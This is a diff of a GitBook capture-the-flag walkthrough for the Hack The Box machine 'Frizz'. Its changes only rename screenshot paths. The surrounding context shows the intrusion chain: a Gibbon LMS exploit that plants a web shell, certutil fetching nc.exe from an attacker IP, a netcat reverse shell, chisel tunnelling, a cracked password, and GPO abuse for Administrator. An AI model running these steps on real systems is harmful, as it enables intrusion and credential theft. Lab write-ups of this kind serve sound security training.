@@ -32,7 +32,7 @@ mkdir {nmap, content,script,exploit}
 ping -c 1 10.129.232.168
 ```
 
-<figure><img src="../../.gitbook/assets/image (4) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 #### Scan all TCP ports
 
@@ -44,7 +44,7 @@ The scan exposes the following ports:
 
 > 22,53,80,88,135,139,389,445,464,593,636,3268,3269,9389,49664,49667,49670,50384,50388,50398
 
-<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 #### Identify the exposed services
 
@@ -54,7 +54,7 @@ nmap -sCV -p22,53,80,88,135,139,389,445,464,593,636,3268,3269,9389,49664,49667,4
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 The exposed services identify an Active Directory domain. Add its hostnames locally.
 
@@ -66,11 +66,11 @@ echo '10.129.232.168 frizz.htb frizzdc.frizz.htb' >> /etc/hosts
 
 Port `80` serves the `frizzdc.frizz.htb` virtual host.
 
-<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 The login page identifies [Gibbon](https://gibbonedu.org) version `25.0.00`.
 
-<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Initial access — Gibbon LMS arbitrary file write
 
@@ -151,7 +151,7 @@ python3 exploit.py http://frizzdc.frizz.htb
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (6) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (6) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 The exploit creates a web shell at the returned location.
 
@@ -161,7 +161,7 @@ http://frizzdc.frizz.htb/Gibbons-LMS/FUOV.php
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (7) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (7) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Obtain a reverse shell
 
@@ -177,7 +177,7 @@ mkdir c:\temp
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (8) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (8) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 #### Prepare and transfer Netcat
 
@@ -196,7 +196,7 @@ certutil -urlcache -split -f "http://10.10.15.2:8081/nc.exe" "C:\Temp\nc.exe"
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (9) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (9) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Start a listener on port `4444`.
 
@@ -216,7 +216,7 @@ C:\temp\nc.exe -e cmd 10.10.15.2 4444
 
 This returns a command shell.
 
-<figure><img src="../../.gitbook/assets/image (10) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (10) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Recover application credentials
 
@@ -231,7 +231,7 @@ $databaseName = 'gibbon';
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (11) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (11) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 List listening ports and confirm that MySQL is only locally accessible.
 
@@ -241,7 +241,7 @@ Get-NetTCPConnection | Where-Object State -Eq 'Listen'
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (12) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (12) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Tunnel the MySQL service
 
@@ -269,7 +269,7 @@ chisel.exe client 10.10.15.2:9999 R:1234:127.0.0.1:3306
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (13) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (13) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Connect to the forwarded MySQL service.
 
@@ -279,7 +279,7 @@ mysql -h "127.0.0.1" -P "1234" -u "MrGibbonsDB" -p
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (14) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (14) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Select the `gibbon` database and enumerate its tables.
 
@@ -292,7 +292,7 @@ show tables;
 
 The database contains 191 tables.
 
-<figure><img src="../../.gitbook/assets/image (15).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (15) (1).png" alt=""><figcaption></figcaption></figure>
 
 Query the user table for usernames, hashes, and salts.
 
@@ -328,7 +328,7 @@ The recovered password is:
 
 `Jenni_Luvs_Magic23`
 
-<figure><img src="../../.gitbook/assets/image (16).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (16) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Authenticate over SMB with Kerberos
 
@@ -623,7 +623,7 @@ The results identify two abuse opportunities:
 \[!] can modify Default Domain Controllers Policy
 {% endhint %}
 
-<figure><img src="../../.gitbook/assets/image (6) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (6) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Create a new GPO named `localadmin`.
 
@@ -641,7 +641,7 @@ New-GPLink -Name "localadmin" -Target "OU=Domain Controllers,DC=frizz,DC=htb"
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Download SharpGPOAbuse:
 
@@ -663,7 +663,7 @@ gpupdate /force
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Confirm local Administrators group membership.
 
@@ -673,7 +673,7 @@ net localgroup Administrators
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ### Obtain an Administrator shell
 
